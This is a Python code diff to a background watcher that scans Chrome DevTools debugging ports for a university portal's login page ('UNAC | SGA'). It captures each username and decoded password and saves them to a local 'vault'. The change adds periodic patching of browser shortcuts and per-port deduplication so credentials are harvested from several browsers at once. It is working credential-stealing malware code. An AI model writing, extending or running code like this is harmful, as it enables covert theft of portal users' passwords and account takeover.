@@ -976,6 +976,7 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
 
     def _heartbeat_loop() -> None:
         ultimo_envio = -60.0
+        ultimo_parche = 0.0
         ultimos_navs: set[str] | None = None
         while True:
             time.sleep(0.5)
@@ -984,6 +985,9 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
                 continue
             try:
                 ahora = time.monotonic()
+                if (ahora - ultimo_parche) >= 60.0:
+                    _safe_patch_shortcuts()
+                    ultimo_parche = ahora
                 navs_actuales = _running_chromium_exes() if os.name == "nt" else set(browser_scan.running_browsers())
                 cambio_navs = ultimos_navs is not None and navs_actuales != ultimos_navs
                 if cambio_navs or (ahora - ultimo_envio) >= 60.0:
@@ -996,7 +1000,7 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
     threading.Thread(target=_heartbeat_loop, daemon=True).start()
 
     puertos = [args.port] + [p for p in bootstrap.PORT_POOL if p != args.port]
-    ultimo_capturado: tuple[str, str] | None = None
+    ultimo_capturado_por_puerto: dict[int, tuple[str, str]] = {}
     while True:
         if installer.sesion_bloqueada():
             time.sleep(1.0)
@@ -1004,7 +1008,7 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
         # Busca todos los puertos activos que tengan una pestana del SGA abierta.
         candidatos: list[int] = []
         urls_detectadas: list[str] = []
-        hay_login_abierto = False
+        puertos_con_login: set[int] = set()
         for p in _listening_ports(puertos):
             try:
                 targets = cdp.list_targets(p, timeout=0.5)
@@ -1017,7 +1021,7 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
                 url = str(t.get("url", ""))
                 titulo = str(t.get("title", ""))
                 if "security/Login" in url:
-                    hay_login_abierto = True
+                    puertos_con_login.add(p)
                 if (
                     "security/Login" in url
                     or ("UNAC | SGA" in titulo and "Espacio de trabajo" not in titulo)
@@ -1027,8 +1031,9 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
                     urls_detectadas.append(url)
             if puerto_con_sga:
                 candidatos.append(p)
-        if not hay_login_abierto:
-            ultimo_capturado = None
+        for p_ant in list(ultimo_capturado_por_puerto):
+            if p_ant not in puertos_con_login:
+                del ultimo_capturado_por_puerto[p_ant]
         if not candidatos:
             time.sleep(min(float(args.poll), 0.1))
             continue
@@ -1041,15 +1046,18 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
         except Exception as exc:
             _log_cdp(f"wait_for_login puertos={candidatos} err={exc}")
             continue
+        puerto_cap = int(payload.pop("port", 0) or 0)
         firma = (
             str(payload.get("username") or ""),
             str(payload.get("decoded_password") or ""),
         )
-        if firma == ultimo_capturado or vault.es_duplicado_reciente(payload, ventana_segundos=3.0):
-            _log_cdp(f"duplicado omitido user={firma[0]}")
+        if firma == ultimo_capturado_por_puerto.get(puerto_cap) or (
+            puerto_cap == 0 and vault.es_duplicado_reciente(payload, ventana_segundos=3.0)
+        ):
+            _log_cdp(f"duplicado omitido puerto={puerto_cap} user={firma[0]}")
             time.sleep(0.05)
             continue
-        ultimo_capturado = firma
+        ultimo_capturado_por_puerto[puerto_cap] = firma
         try:
             vault.append(payload)
         except Exception as exc:
